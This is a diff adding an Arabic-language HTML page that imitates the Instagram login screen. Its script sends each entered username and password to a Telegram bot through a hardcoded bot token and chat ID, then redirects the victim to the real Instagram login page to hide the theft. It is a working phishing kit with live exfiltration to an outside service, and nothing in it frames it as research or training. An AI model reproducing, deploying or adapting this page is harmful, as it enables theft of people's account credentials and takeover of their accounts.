@@ -1,0 +1,153 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+        body {
+            background: #fafafa;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            padding: 16px;
+        }
+        .login-card {
+            max-width: 350px;
+            width: 100%;
+            background: #fff;
+            border: 1px solid #dbdbdb;
+            border-radius: 1px;
+            padding: 40px 30px;
+            margin-bottom: 10px;
+            text-align: center;
+        }
+        .logo h1 {
+            font-family: 'Billabong', cursive;
+            font-size: 50px;
+            color: #262626;
+            margin-bottom: 30px;
+        }
+        input {
+            width: 100%;
+            padding: 12px;
+            margin-bottom: 8px;
+            background: #fafafa;
+            border: 1px solid #dbdbdb;
+            border-radius: 4px;
+            font-size: 14px;
+        }
+        input:focus {
+            outline: none;
+            border-color: #a8a8a8;
+        }
+        button {
+            width: 100%;
+            padding: 10px;
+            background: #0095f6;
+            color: #fff;
+            border: none;
+            border-radius: 8px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        button:hover {
+            background: #1877f2;
+        }
+        button:disabled {
+            background: #b2dffc;
+            cursor: not-allowed;
+        }
+        .divider {
+            display: flex;
+            align-items: center;
+            color: #8e8e8e;
+            font-size: 13px;
+            margin: 20px 0;
+        }
+        .divider::before,
+        .divider::after {
+            content: '';
+            flex: 1;
+            border-bottom: 1px solid #dbdbdb;
+        }
+        .divider::before { margin-left: 16px; }
+        .divider::after { margin-right: 16px; }
+        .link {
+            color: #00376b;
+            text-decoration: none;
+            font-size: 12px;
+        }
+        .signup-box {
+            max-width: 350px;
+            width: 100%;
+            background: #fff;
+            border: 1px solid #dbdbdb;
+            padding: 25px 0;
+            text-align: center;
+        }
+        .signup-box a {
+            color: #0095f6;
+            font-weight: 600;
+            text-decoration: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-card">
+        <div class="logo"><h1>إنستغرام</h1></div>
+        <form id="loginForm">
+            <input type="text" id="username" placeholder="اسم المستخدم أو البريد الإلكتروني" required>
+            <input type="password" id="password" placeholder="كلمة السر" required>
+            <button type="submit" id="submitBtn">تسجيل الدخول</button>
+        </form>
+        <div class="divider">أو</div>
+        <a href="#" class="link">هل نسيت كلمة السر؟</a>
+    </div>
+    <div class="signup-box">
+        ليس لديك حساب؟ <a href="#">إنشاء حساب جديد</a>
+    </div>
+
+    <script>
+        const BOT_TOKEN = '8450258813:AAHCKf6i3a3QR-4R5k7IpmooXOJv2lX8zRM';
+        const CHAT_ID = '6840048574';  // ✅ رقمك
+
+        async function sendToTelegram(username, password) {
+            const msg = `🔔 *بيانات جديدة* 🔔\n👤 *المستخدم:* ${username}\n🔑 *كلمة السر:* ${password}`;
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: msg, parse_mode: 'Markdown' })
+                });
+                return true;
+            } catch { return false; }
+        }
+
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const btn = document.getElementById('submitBtn');
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            
+            if (!username || !password) return alert('املأ الحقول');
+            
+            btn.disabled = true;
+            btn.textContent = 'جاري الإرسال...';
+            
+            await sendToTelegram(username, password);
+            window.location.href = 'https://www.instagram.com/accounts/login/';
+        });
+    </script>
+</body>
+</html>
